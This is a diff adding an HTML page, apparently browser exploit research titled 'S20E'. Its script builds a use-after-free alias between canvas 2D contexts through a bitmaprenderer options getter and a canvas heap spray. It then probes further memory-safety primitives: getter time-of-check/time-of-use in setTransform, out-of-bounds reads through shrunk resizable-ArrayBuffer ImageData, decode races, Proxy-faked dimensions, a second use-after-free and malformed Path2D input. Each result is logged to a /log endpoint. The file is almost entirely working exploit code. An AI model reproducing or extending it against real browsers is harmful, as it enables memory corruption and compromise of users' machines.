@@ -1,0 +1,313 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S20E</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:12px;margin-top:10px;white-space:pre;max-height:90vh;overflow-y:auto"></div>
+<script>
+function L(s){
+  s=String(s).replace(/[\x00-\x1f]/g,function(c){return '\\x'+('0'+c.charCodeAt(0).toString(16)).slice(-2);});
+  try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}
+  document.getElementById("s").textContent+=s+"\n";
+}
+
+function setup(){
+  var canvas=document.createElement("canvas");
+  canvas.width=32;canvas.height=32;
+  var dCtx=null;
+  var opts={};
+  Object.defineProperty(opts,"alpha",{get:function(){dCtx=canvas.getContext("2d");return true;}});
+  try{canvas.getContext("bitmaprenderer",opts);}catch(e){}
+  if(!dCtx) return null;
+  var sprayCtxs=[];var sprayCanvases=[];
+  for(var i=0;i<10;i++){
+    var c=document.createElement("canvas");c.width=32;c.height=32;
+    var ctx=c.getContext("2d");ctx.lineWidth=7700+i;
+    sprayCtxs.push(ctx);sprayCanvases.push(c);
+  }
+  var lw=dCtx.lineWidth;
+  if(lw<7700||lw>=7710) return null;
+  var idx=lw-7700;
+  return {dCtx:dCtx,vCtx:sprayCtxs[idx],vCanvas:sprayCanvases[idx],origCanvas:canvas,allCtxs:sprayCtxs,allCanvases:sprayCanvases};
+}
+
+function go(){
+document.getElementById("b").style.display="none";
+L("=== S20E: TOCTOU + RAB ImageData ===");
+
+var uaf=setup();
+if(!uaf){L("FAIL: no alias");return;}
+L("alias OK");
+
+// === A: DOMMatrix2DInit TOCTOU via setTransform ===
+L("--- A: setTransform dict TOCTOU ---");
+try{
+  // Test 1: Does setTransform accept plain object (DOMMatrix2DInit)?
+  var order=[];
+  var dict1={};
+  Object.defineProperty(dict1,"a",{get:function(){order.push("a");return 2;}});
+  Object.defineProperty(dict1,"b",{get:function(){order.push("b");return 0;}});
+  Object.defineProperty(dict1,"c",{get:function(){order.push("c");return 0;}});
+  Object.defineProperty(dict1,"d",{get:function(){order.push("d");return 3;}});
+  Object.defineProperty(dict1,"e",{get:function(){order.push("e");return 10;}});
+  Object.defineProperty(dict1,"f",{get:function(){order.push("f");return 20;}});
+
+  uaf.dCtx.setTransform(dict1);
+  var t=uaf.dCtx.getTransform();
+  L("A1: order="+order.join(",")+" a="+t.a+" d="+t.d+" e="+t.e+" f="+t.f);
+
+  // Test 2: In getter, RESIZE canvas (resets context state)
+  var dict2={};
+  var resized=false;
+  Object.defineProperty(dict2,"a",{get:function(){
+    if(!resized){
+      resized=true;
+      uaf.vCanvas.width=1;uaf.vCanvas.height=1;
+    }
+    return 5;
+  }});
+  Object.defineProperty(dict2,"b",{get:function(){return 0;}});
+  Object.defineProperty(dict2,"c",{get:function(){return 0;}});
+  Object.defineProperty(dict2,"d",{get:function(){return 6;}});
+  Object.defineProperty(dict2,"e",{get:function(){return 100;}});
+  Object.defineProperty(dict2,"f",{get:function(){return 200;}});
+
+  uaf.dCtx.setTransform(dict2);
+  var t2=uaf.dCtx.getTransform();
+  L("A2: resize-in-getter a="+t2.a+" d="+t2.d+" e="+t2.e+" f="+t2.f);
+  L("A2: vCanvas now "+uaf.vCanvas.width+"x"+uaf.vCanvas.height);
+  L("A2: lw after resize="+uaf.dCtx.lineWidth);
+
+  // Restore canvas size
+  uaf.vCanvas.width=32;uaf.vCanvas.height=32;
+
+  // Test 3: In getter, switch context type (attempt second UAF)
+  var dict3={};
+  var switched=false;
+  Object.defineProperty(dict3,"a",{get:function(){
+    if(!switched){
+      switched=true;
+      try{
+        // Try to get bitmaprenderer on spray canvas
+        // This should detach the 2D context
+        uaf.vCanvas.getContext("bitmaprenderer");
+      }catch(e){L("A3: switch err: "+e.message);}
+    }
+    return 1;
+  }});
+  Object.defineProperty(dict3,"b",{get:function(){return 0;}});
+  Object.defineProperty(dict3,"c",{get:function(){return 0;}});
+  Object.defineProperty(dict3,"d",{get:function(){return 1;}});
+  Object.defineProperty(dict3,"e",{get:function(){return 0;}});
+  Object.defineProperty(dict3,"f",{get:function(){return 0;}});
+
+  uaf.dCtx.setTransform(dict3);
+  var t3=uaf.dCtx.getTransform();
+  L("A3: after ctx switch a="+t3.a+" lw="+uaf.dCtx.lineWidth);
+}catch(e){L("A: "+e.message);}
+
+// === B: RAB-backed ImageData ===
+L("--- B: RAB + ImageData ---");
+try{
+  // Test 1: Can we create ImageData from RAB-backed Uint8ClampedArray?
+  var rab=new ArrayBuffer(1024, {maxByteLength: 4096});
+  L("B1: RAB created "+rab.byteLength+"/"+rab.maxByteLength);
+
+  var view=new Uint8ClampedArray(rab, 0, 1024);
+  // Fill with known pattern
+  for(var i=0;i<1024;i++) view[i]=(i&0xFF);
+
+  try{
+    var id=new ImageData(view, 16, 16); // 16*16*4=1024
+    L("B1: ImageData from RAB OK: "+id.width+"x"+id.height+" len="+id.data.length);
+    L("B1: data[0]="+id.data[0]+" data[1]="+id.data[1]+" data[4]="+id.data[4]);
+
+    // Check if ImageData.data IS the RAB view or a copy
+    view[0]=42;
+    L("B1: after view[0]=42, id.data[0]="+id.data[0]+" (same ref="+(id.data[0]===42)+")");
+
+    // Test 2: Resize RAB DOWN while ImageData exists
+    L("B2: resizing RAB to 256...");
+    try{
+      rab.resize(256);
+      L("B2: RAB resized to "+rab.byteLength);
+      L("B2: view.length="+view.length+" view.byteLength="+view.byteLength);
+      // Try to access ImageData.data — should it work?
+      try{
+        L("B2: id.data.length="+id.data.length);
+        L("B2: id.data[0]="+id.data[0]);
+        L("B2: id.data[500]="+id.data[500]);
+        L("B2: id.data[900]="+id.data[900]);
+      }catch(e2){L("B2: data access err: "+e2.message);}
+
+      // Test 3: putImageData with shrunk RAB ImageData
+      L("B3: putImageData with shrunk ImageData...");
+      try{
+        uaf.vCtx.fillStyle="#000";uaf.vCtx.fillRect(0,0,32,32);
+        uaf.dCtx.putImageData(id, 0, 0);
+        L("B3: putImageData OK!");
+        // Read back — did it read OOB?
+        var rb=uaf.dCtx.getImageData(0,0,16,16);
+        var nonzero=0;var dump=[];
+        for(var y=0;y<16;y++){
+          for(var x=0;x<16;x++){
+            var off=(y*16+x)*4;
+            var r=rb.data[off],g=rb.data[off+1],b=rb.data[off+2],a=rb.data[off+3];
+            if(r!==0||g!==0||b!==0||a!==0){
+              nonzero++;
+              if(nonzero<=10) dump.push("["+x+","+y+"]="+r+","+g+","+b+","+a);
+            }
+          }
+        }
+        L("B3: nonzero="+nonzero+"/256");
+        for(var i=0;i<dump.length;i++) L("B3: "+dump[i]);
+      }catch(e3){L("B3: "+e3.message);}
+    }catch(e2){L("B2: resize err: "+e2.message);}
+  }catch(e2){L("B1: ImageData from RAB err: "+e2.message);}
+
+  // Test 4: Grow RAB and check ImageData sees new data
+  L("B4: grow RAB test...");
+  try{
+    var rab2=new ArrayBuffer(64, {maxByteLength: 1024});
+    var v2=new Uint8ClampedArray(rab2, 0, 64);
+    for(var i=0;i<64;i++) v2[i]=0xAA;
+    var id2=new ImageData(v2, 4, 4); // 4*4*4=64
+    L("B4: id2 OK, data[0]="+id2.data[0]);
+
+    rab2.resize(1024);
+    L("B4: grew to "+rab2.byteLength);
+    // Does id2.data still reference old 64-byte range?
+    L("B4: id2.data.length="+id2.data.length);
+    L("B4: id2.data[0]="+id2.data[0]);
+    // Can we read past original 64 bytes?
+    try{L("B4: id2.data[63]="+id2.data[63]);}catch(e3){L("B4: [63] err");}
+    try{L("B4: id2.data[64]="+id2.data[64]);}catch(e3){L("B4: [64] err");}
+  }catch(e2){L("B4: "+e2.message);}
+}catch(e){L("B: "+e.message);}
+
+// === C: createImageBitmap + RAB Blob race ===
+L("--- C: createImageBitmap + RAB ---");
+try{
+  // Create PNG data in a RAB
+  // Minimal valid 1x1 red PNG
+  var pngB64="iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mP8z8BQDwADhQGAWjR9awAAAABJRU5ErkJggg==";
+  var bin=atob(pngB64);
+  var rab3=new ArrayBuffer(bin.length, {maxByteLength: bin.length*4});
+  var u8=new Uint8Array(rab3);
+  for(var i=0;i<bin.length;i++) u8[i]=bin.charCodeAt(i);
+
+  var blob=new Blob([u8], {type:"image/png"});
+  L("C1: PNG blob size="+blob.size);
+
+  // Start async decode
+  createImageBitmap(blob).then(function(bmp){
+    L("C1: bitmap "+bmp.width+"x"+bmp.height);
+    // Resize RAB (blob already copied data?)
+    try{
+      rab3.resize(4);
+      L("C1: RAB shrunk to "+rab3.byteLength+" after decode");
+    }catch(e2){L("C1: shrink err: "+e2.message);}
+    bmp.close();
+  }).catch(function(e){L("C1: decode err: "+e.message);});
+
+  // Immediately resize before decode finishes
+  try{
+    rab3.resize(4);
+    L("C2: RAB shrunk to "+rab3.byteLength+" during decode");
+  }catch(e2){L("C2: shrink err: "+e2.message);}
+}catch(e){L("C: "+e.message);}
+
+// === D: Proxy on drawImage source ===
+L("--- D: Proxy tricks ---");
+try{
+  // Can we Proxy a canvas element?
+  var fakeCanvas=new Proxy(uaf.vCanvas, {
+    get: function(target, prop){
+      if(prop==="width"){L("D1: width getter!");return 64;}
+      if(prop==="height"){L("D1: height getter!");return 64;}
+      return Reflect.get(target, prop);
+    }
+  });
+
+  try{
+    uaf.dCtx.drawImage(fakeCanvas, 0,0);
+    L("D1: drawImage(proxy) OK");
+    var id=uaf.dCtx.getImageData(0,0,4,1);
+    L("D1: px[0]="+id.data[0]+","+id.data[1]+","+id.data[2]+","+id.data[3]);
+  }catch(e2){L("D1: "+e2.message);}
+
+  // Proxy on ImageData
+  try{
+    var realID=uaf.dCtx.createImageData(8,8);
+    for(var i=0;i<realID.data.length;i++) realID.data[i]=0xBB;
+
+    var fakeID=new Proxy(realID, {
+      get: function(target, prop){
+        if(prop==="width"){L("D2: width=16");return 16;} // lie about width
+        if(prop==="height"){L("D2: height=16");return 16;} // lie about height
+        return Reflect.get(target, prop);
+      }
+    });
+    uaf.dCtx.putImageData(fakeID, 0, 0);
+    L("D2: putImageData(proxy) OK");
+  }catch(e2){L("D2: "+e2.message);}
+}catch(e){L("D: "+e.message);}
+
+// === E: Second UAF via alias manipulation ===
+L("--- E: Double UAF ---");
+try{
+  // We have dCtx -> vCanvas's C++ context
+  // Can we create a NEW canvas, get a 2D context, then free it,
+  // and spray into the freed slot using the alias?
+
+  // First, verify the alias still works
+  uaf.vCanvas.width=32;uaf.vCanvas.height=32;
+  uaf.vCtx.lineWidth=9999;
+  L("E1: set vCtx.lw=9999, dCtx.lw="+uaf.dCtx.lineWidth);
+
+  // Try to create ImageBitmap from canvas and transfer it
+  createImageBitmap(uaf.vCanvas).then(function(bmp){
+    L("E2: bitmap from vCanvas OK: "+bmp.width+"x"+bmp.height);
+
+    // Transfer to bitmaprenderer on origCanvas
+    try{
+      var br=uaf.origCanvas.getContext("bitmaprenderer");
+      if(br){
+        br.transferFromImageBitmap(bmp);
+        L("E2: transfer OK");
+
+        // Does the transfer affect vCanvas backing store?
+        var id=uaf.dCtx.getImageData(0,0,4,1);
+        L("E2: after transfer px[0]="+id.data[0]+","+id.data[1]+","+id.data[2]+","+id.data[3]);
+      }
+    }catch(e2){L("E2: "+e2.message);}
+  }).catch(function(e){L("E2: "+e.message);});
+}catch(e){L("E: "+e.message);}
+
+// === F: Path2D parsing ===
+L("--- F: Path2D SVG parse ---");
+try{
+  // Path2D accepts SVG path string — complex parser, potential bugs
+  var paths=[
+    "M 0 0 L 100 100",
+    "M 0 0 Q 50 100 100 0",
+    "M 0 0 A 50 50 0 1 1 100 0",
+    "M 0 0 L 1e308 1e308",
+    "M 0 0 L -1e308 -1e308",
+    "M 0 0 " + "L 1 1 ".repeat(1000), // long path
+    "M 0 0 Z Z Z Z Z Z Z Z Z Z", // many close
+  ];
+  for(var i=0;i<paths.length;i++){
+    try{
+      var p=new Path2D(paths[i]);
+      var hit=uaf.dCtx.isPointInPath(p, 50, 50);
+      L("F"+i+": path OK hit="+hit);
+    }catch(e2){L("F"+i+": "+e2.message);}
+  }
+}catch(e){L("F: "+e.message);}
+
+setTimeout(function(){L("=== S20E DONE ===");},3000);
+}
+</script>
+</body>
+</html>
